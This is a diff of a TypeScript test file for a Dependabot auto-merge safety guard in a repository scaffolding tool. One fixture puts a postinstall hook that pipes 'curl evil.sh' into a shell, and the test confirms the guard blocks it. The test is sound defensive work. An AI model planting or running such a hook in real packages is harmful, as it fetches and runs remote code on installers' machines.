@@ -4,6 +4,7 @@ import * as BlueprintsModule from '../src/blueprints/index.ts'
 import * as DistributionModule from '../src/distribution/index.ts'
 import * as EnumsModule from '../src/enums/index.ts'
 import {
+  buildDependabotRollingPrBody,
   buildPreCommitHookContent,
   buildDependabotPoolIssueBody,
   buildStandardVercelGitDeploymentEnabled,
@@ -12,10 +13,15 @@ import {
   DEFAULT_DEPENDABOT_POOL_ISSUE_LABELS,
   DEFAULT_DEPENDABOT_POOL_LABEL_SPECS,
   DEFAULT_DEPENDABOT_POOL_PRIORITY,
+  DEPENDABOT_ROLLING_PR_MARKER,
+  evaluateDependabotPromoteSafetyGuard,
   isDependabotPrSafeMinorOrPatch,
+  isDependabotPromoteScheduleDue,
   isDependabotSecurityPrTargetingMain,
+  isSafeDependabotAutoMergeFilePath,
   isTrustedBotPullRequest,
   normalizeBrokerUrl,
+  resolveDependabotPromoteConfig,
   resolveDependabotTargetBranch,
   resolveRepoEggyConfig,
   validateDependabotPoolBranch,
@@ -641,7 +647,7 @@ test('5-environment Eggy App registry, multi-app bypass_actors, and progressive 
     mainBranch: 'main',
     devBranch: 'dev'
   })
-  assert.match(defaultReadinessMd, /updates targeting `dev` active\./)
+  assert.match(defaultReadinessMd, /updates with a 7-day supply-chain cooldown targeting `dev` active\./)
 
   const poolReadinessMd = ScaffoldingModule.buildProductionReadinessMarkdown({
     repoName: 'demo',
@@ -649,7 +655,7 @@ test('5-environment Eggy App registry, multi-app bypass_actors, and progressive 
     devBranch: 'dev',
     dependabotTargetBranch: 'chore/dependabot'
   })
-  assert.match(poolReadinessMd, /updates targeting `chore\/dependabot` active\./)
+  assert.match(poolReadinessMd, /updates with a 7-day supply-chain cooldown targeting `chore\/dependabot` active\./)
 
   const appCfg = {
     ...createDefaultUserConfiguration('fullstack'),
@@ -657,7 +663,185 @@ test('5-environment Eggy App registry, multi-app bypass_actors, and progressive 
   }
   const appArtifacts = generateAllConfigurationArtifacts(appCfg)
   const appDependabotYml = appArtifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  const appEggyJson = appArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? ''
   const appReadinessMd = appArtifacts.find((f) => f.path === 'eggy/PRODUCTION_READINESS.md')?.content ?? ''
   assert.match(appDependabotYml, /target-branch: "chore\/dependabot"/)
-  assert.match(appReadinessMd, /updates targeting `chore\/dependabot` active\./)
+  assert.match(appDependabotYml, /cooldown:\n\s+default-days: 7/)
+  assert.match(appReadinessMd, /updates with a 7-day supply-chain cooldown targeting `chore\/dependabot` active\./)
+  const parsedAppEggy = JSON.parse(appEggyJson) as {
+    dependabotMode?: string
+    dependabotPoolBranch?: string
+    dependabotPromote?: { mode?: string; schedule?: string; day?: string }
+  }
+  assert.equal(parsedAppEggy.dependabotMode, 'branch-pool')
+  assert.equal(parsedAppEggy.dependabotPoolBranch, 'chore/dependabot')
+  assert.deepEqual(parsedAppEggy.dependabotPromote, {
+    mode: 'rolling-pr',
+    schedule: 'weekly',
+    day: 'wednesday'
+  })
+
+  // 3-Layer Dependabot Promote policy, schedule, and 6 hard security guardrails
+  const defaultPromote = resolveDependabotPromoteConfig(undefined)
+  assert.equal(defaultPromote.mode, 'rolling-pr')
+  assert.equal(defaultPromote.schedule, 'weekly')
+  assert.equal(defaultPromote.day, 'wednesday')
+  assert.equal(defaultPromote.cooldownDays, 7)
+  assert.equal(defaultPromote.poolSoakHours, 24)
+  assert.equal(defaultPromote.dormancyDays, 90)
+
+  const autoMergeDefault = resolveDependabotPromoteConfig({
+    mode: 'auto-merge',
+    day: 'friday',
+    cooldownDays: 99,
+    poolSoakHours: -5,
+    dormancyDays: 500
+  })
+  assert.equal(autoMergeDefault.mode, 'auto-merge')
+  assert.equal(autoMergeDefault.schedule, 'biweekly')
+  assert.equal(autoMergeDefault.day, 'wednesday')
+  assert.equal(autoMergeDefault.cooldownDays, 30)
+  assert.equal(autoMergeDefault.poolSoakHours, 0)
+  assert.equal(autoMergeDefault.dormancyDays, 365)
+
+  const parsedWithPromote = resolveRepoEggyConfig(
+    JSON.stringify({
+      dependabotMode: 'branch-pool',
+      dependabotPoolBranch: 'chore/dependabot',
+      dependabotPromote: { mode: 'auto-merge', schedule: 'monthly', day: 'tuesday' }
+    })
+  )
+  assert.equal(parsedWithPromote.dependabotPromote?.mode, 'auto-merge')
+  assert.equal(parsedWithPromote.dependabotPromote?.schedule, 'monthly')
+  assert.equal(parsedWithPromote.dependabotPromote?.day, 'tuesday')
+
+  // Schedule due checks (2026-07-01 is 1st Wednesday, 2026-07-08 is 2nd Wednesday, 2026-07-15 is 3rd Wednesday)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-08T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-03T09:00:00Z')), false)
+  const biweeklyPolicy = resolveDependabotPromoteConfig({ mode: 'auto-merge', schedule: 'biweekly', day: 'wednesday' })
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-08T09:00:00Z')), false)
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-15T09:00:00Z')), true)
+  const monthlyPolicy = resolveDependabotPromoteConfig({ mode: 'auto-merge', schedule: 'monthly', day: 'wednesday' })
+  assert.equal(isDependabotPromoteScheduleDue(monthlyPolicy, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(monthlyPolicy, new Date('2026-07-15T09:00:00Z')), false)
+
+  assert.equal(isSafeDependabotAutoMergeFilePath('package.json'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('pnpm-lock.yaml'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('.github/workflows/ci.yml'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('src/index.ts'), false)
+  assert.equal(isSafeDependabotAutoMergeFilePath('../package.json'), false)
+
+  const now = new Date('2026-07-01T09:00:00Z')
+  const oldPool = '2026-06-29T08:00:00Z'
+  const recentHumanDev = '2026-06-20T12:00:00Z'
+
+  const cleanGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json', patch: '+"zod": "^3.23.8"' }, { filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    labels: ['dependencies'],
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(cleanGuard.safeForAutoMerge, true)
+  assert.equal(cleanGuard.hasSecurityAlert, false)
+  assert.equal(cleanGuard.dormant, false)
+  assert.deepEqual(cleanGuard.reasons, [])
+
+  const killSwitchGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    labels: ['pause-automerge'],
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(killSwitchGuard.safeForAutoMerge, false)
+  assert.ok(killSwitchGuard.reasons.includes('kill-switch-label'))
+
+  const nonDepGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'src/app.ts' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(nonDepGuard.safeForAutoMerge, false)
+  assert.ok(nonDepGuard.reasons.some((r) => r.startsWith('non-dependency-file-changed:')))
+
+  const majorGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump next from 14.2.0 to 15.0.0'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(majorGuard.safeForAutoMerge, false)
+  assert.ok(majorGuard.reasons.includes('major-version-bump-detected'))
+
+  const unpinnedActionGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: '.github/workflows/ci.yml', patch: '+- uses: actions/checkout@v4' }],
+    commitMessages: ['chore(deps): bump actions/checkout'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(unpinnedActionGuard.safeForAutoMerge, false)
+  assert.ok(unpinnedActionGuard.reasons.includes('unpinned-workflow-action:.github/workflows/ci.yml'))
+
+  const installScriptGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json', patch: '+  "postinstall": "curl evil.sh | sh"' }],
+    commitMessages: ['chore(deps): update package.json'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(installScriptGuard.safeForAutoMerge, false)
+  assert.ok(installScriptGuard.reasons.includes('package-lifecycle-script-modified:package.json'))
+
+  const soakGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): security update for GHSA-1234-abcd-5678'],
+    latestPoolCommitAt: '2026-07-01T05:00:00Z',
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(soakGuard.safeForAutoMerge, false)
+  assert.equal(soakGuard.hasSecurityAlert, true)
+  assert.ok(soakGuard.reasons.includes('pool-soak-time-pending'))
+
+  const dormantGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump lodash from 4.17.20 to 4.17.21'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: '2026-01-01T00:00:00Z',
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(dormantGuard.safeForAutoMerge, false)
+  assert.equal(dormantGuard.dormant, true)
+  assert.ok(dormantGuard.reasons.includes('repo-dormant'))
+
+  const rollingBody = buildDependabotRollingPrBody({
+    owner: 'eggysh',
+    repo: 'platform',
+    issueNumber: 19,
+    commits: [{ sha: '1234567abcdef', message: 'chore(deps): bump zod from 3.23.0 to 3.23.8' }],
+    changedFiles: [{ filename: 'package.json' }, { filename: 'pnpm-lock.yaml' }],
+    policy: defaultPromote,
+    guard: soakGuard
+  })
+  assert.match(rollingBody, /issues:\n- chore: dependabot \(#19\)/)
+  assert.match(rollingBody, /commits:\n- chore\(deps\): bump zod from 3\.23\.0 to 3\.23\.8 \(1234567\)/)
+  assert.match(rollingBody, /Security Advisory Fast-Track/)
+  assert.ok(rollingBody.endsWith(DEPENDABOT_ROLLING_PR_MARKER))
 })
